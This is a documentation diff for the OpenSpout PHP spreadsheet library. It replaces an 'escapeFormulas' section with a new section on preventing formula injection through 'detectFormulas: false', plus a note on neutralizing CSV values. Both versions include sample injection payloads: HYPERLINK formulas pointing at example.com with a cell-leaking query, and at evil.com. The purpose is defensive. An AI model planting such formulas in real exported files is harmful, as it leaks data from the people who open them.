@@ -764,6 +764,38 @@ $cell = Cell::fromValue('Order 4711', null, null, Hyperlink::toCell('A42', 'Orde
 $cell = Cell::fromValue('Click me', null, null, Hyperlink::toUrl('https://example.com')->withTooltip('Opens example.com'));
 ```
 
+## Formulas and untrusted data
+
+`Cell::fromValue()`, and therefore `Row::fromValues()`, `Row::fromValuesWithStyle()` and `Row::fromValuesWithStyles()`,
+turn every string starting with `=` into a `FormulaCell`. This is convenient when you write your own formulas, but it
+is dangerous with data you don't control (user input, database content, imported files): a value such as
+`=HYPERLINK("https://example.com/?leak="&A1, "Click me")` would be written as a real formula, and evaluated by the
+spreadsheet application that opens the file. This is known as formula injection
+([CWE-1236](https://cwe.mitre.org/data/definitions/1236.html)).
+
+Pass `detectFormulas: false` to keep such strings as plain text: they become a `StringCell` instead of a `FormulaCell`.
+Other value types (numbers, booleans, dates...) are not affected.
+
+```php
+use OpenSpout\Common\Entity\Cell;
+use OpenSpout\Common\Entity\Row;
+
+Cell::fromValue('=SUM(A1:A2)');                         // FormulaCell
+Cell::fromValue('=SUM(A1:A2)', detectFormulas: false);  // StringCell, shown as "=SUM(A1:A2)"
+
+$row = Row::fromValues($untrustedValues, detectFormulas: false);
+$row = Row::fromValuesWithStyle($untrustedValues, $style, detectFormulas: false);
+$row = Row::fromValuesWithStyles($untrustedValues, $columnStyles, detectFormulas: false);
+```
+
+> #### Note on CSV files
+>
+> This protects XLSX and ODS files only, where a `StringCell` is always stored as text.
+> A CSV file has no cell types: the CSV writer writes a `StringCell` and a `FormulaCell` the same way, and
+> spreadsheet applications may evaluate any value starting with `=`, `+`, `-`, `@`, a tab or a carriage return when
+> opening it. If you write untrusted data to CSV, you need to neutralize those values yourself, for example by
+> prefixing them with a single quote (`'`), as recommended by [OWASP](https://owasp.org/www-community/attacks/CSV_Injection).
+
 ## Playing with sheets
 
 When creating a XLSX or ODS file, it is possible to control which sheet the data will be written into. At any time, you
@@ -858,53 +890,6 @@ There are a number of ways to protect the editing of a spreadsheet.
 >
 > These protections are trivial to remove/bypass. They are only enforced if the application reading the spreadsheet
 > chooses to respect them. They should not be relied upon.
-
-## Formula Injection Protection
-
-When exporting user-controlled data to spreadsheet files, there is a risk of formula injection attacks (also known as
-CSV Injection, [CWE-1236](https://cwe.mitre.org/data/definitions/1236.html)). This occurs when cell values starting
-with certain characters (`=`, `+`, `-`, `@`, tab, or carriage return) are interpreted as formulas by spreadsheet
-applications, potentially allowing attackers to execute arbitrary commands or exfiltrate data.
-
-By default, OpenSpout treats strings starting with `=` as formulas (creating `FormulaCell`). To prevent this behavior
-when writing untrusted data, use the `escapeFormulas` parameter:
-
-```php
-use OpenSpout\Common\Entity\Cell;
-use OpenSpout\Common\Entity\Row;
-
-// Without escapeFormulas (default): "=SUM(A1:A2)" becomes a FormulaCell
-$cell = Cell::fromValue('=SUM(A1:A2)'); // FormulaCell - formula is executed
-
-// With escapeFormulas: "=SUM(A1:A2)" becomes a StringCell (literal text)
-$cell = Cell::fromValue('=SUM(A1:A2)', escapeFormulas: true); // StringCell - displayed as text
-
-// Row factory methods also support escapeFormulas
-$row = Row::fromValues(['=HYPERLINK("http://evil.com","Click")', 'Safe text'], escapeFormulas: true);
-$row = Row::fromValuesWithStyle($values, $style, escapeFormulas: true);
-$row = Row::fromValuesWithStyles($values, $styles, escapeFormulas: true);
-```
-
-> #### When to use `escapeFormulas`
->
-> Enable this option whenever you export data that may contain user input, database values, or any content not
-> explicitly intended to be formulas. Common scenarios include:
->
-> - Admin export features (user lists, order exports, reports)
-> - Data migration tools
-> - Any export where cell values come from external sources
-
-You can also check if a string would trigger formula execution using the `Cell::isFormulaTrigger()` method:
-
-```php
-use OpenSpout\Common\Entity\Cell;
-
-Cell::isFormulaTrigger('=SUM(A1)');  // true
-Cell::isFormulaTrigger('+100');       // true
-Cell::isFormulaTrigger('-50');        // true
-Cell::isFormulaTrigger('@username');  // true
-Cell::isFormulaTrigger('Hello');      // false
-```
 
 ### Workbook Protection
 
